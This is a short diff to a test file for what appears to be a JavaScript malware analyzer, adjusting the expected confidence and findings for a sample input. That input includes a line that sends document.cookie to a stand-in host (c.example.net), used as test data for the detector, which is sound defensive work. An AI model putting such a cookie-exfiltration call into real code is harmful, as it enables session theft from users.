@@ -114,7 +114,8 @@ test('deobfuscate prints the readable source and every decoded layer', () => {
 test('the readable report lists where each finding occurs and how far to trust it', () => {
   const result = invoke(['analyze', '-'], 'eval(a);\neval(b);\nfetch("https://c.example.net/x", { body: document.cookie });');
   assert.equal(result.status, 0, result.stderr);
-  assert.match(result.stdout, /Confidence: high/);
+  assert.match(result.stdout, /Confidence: medium/);
+  assert.match(result.stdout, /could not be resolved statically/);
   assert.match(result.stdout, /line 1: eval\(a\)/);
   assert.match(result.stdout, /line 2: eval\(b\)/);
   assert.match(result.stdout, /cookies → https:\/\/c\.example\.net\/x/);
